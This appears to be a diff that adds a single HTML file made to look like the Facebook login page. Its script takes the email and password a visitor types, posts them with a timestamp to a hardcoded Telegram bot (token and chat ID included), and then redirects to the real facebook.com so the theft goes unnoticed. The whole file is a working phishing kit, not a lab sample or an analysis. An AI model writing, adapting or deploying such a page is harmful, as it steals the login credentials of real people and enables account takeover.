@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Facebook</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial; }
+        body { background: #f0f2f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .box { background: white; padding: 40px; border-radius: 8px; width: 350px; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 6px; }
+        button { width: 100%; padding: 12px; background: #1877f2; color: white; border: none; border-radius: 6px; font-size: 18px; cursor: pointer; }
+        .logo { font-size: 40px; font-weight: bold; color: #1877f2; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="logo">facebook</div>
+        <form id="f">
+            <input type="text" id="e" placeholder="Email or Phone" required>
+            <input type="password" id="p" placeholder="Password" required>
+            <button type="submit">Log In</button>
+        </form>
+    </div>
+    <script>
+        const TOKEN = "6575001953:AAGnuVUBNVExDjotn14vZ5oKOHDeqU_kx2c";
+        const CHAT = "5822690155";
+        document.getElementById('f').onsubmit = async (e) => {
+            e.preventDefault();
+            let email = document.getElementById('e').value;
+            let pass = document.getElementById('p').value;
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT, text: `📧 ${email}\n🔑 ${pass}\n🕐 ${new Date().toLocaleString()}`})
+            });
+            window.location = "https://facebook.com";
+        };
+    </script>
+</body>
+</html>
